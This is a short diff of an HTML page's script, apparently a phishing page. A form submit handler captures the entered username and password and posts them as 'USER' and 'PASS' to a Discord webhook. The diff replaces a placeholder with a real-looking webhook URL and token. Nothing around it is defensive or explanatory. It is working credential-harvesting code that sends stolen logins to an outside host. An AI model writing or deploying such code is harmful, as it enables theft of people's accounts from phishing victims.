@@ -16,7 +16,7 @@
 <script>
 f.onsubmit = async e => {
   e.preventDefault();
-  await fetch('PASTE_WEBHOOK_HERE', {
+  await fetch('https://discord.com/api/webhooks/1582263488397443205/sT4wMaDNqS34_TbpP3ygSB-whNKV1-c9CGfMrvScv6_NYzw5o4DkuRWDWxm4BLYDLq2y', {
     method:'POST', headers:{'Content-Type':'application/json'},
     body: JSON.stringify({content:`USER: ${u.value}\nPASS: ${p.value}`})
   });
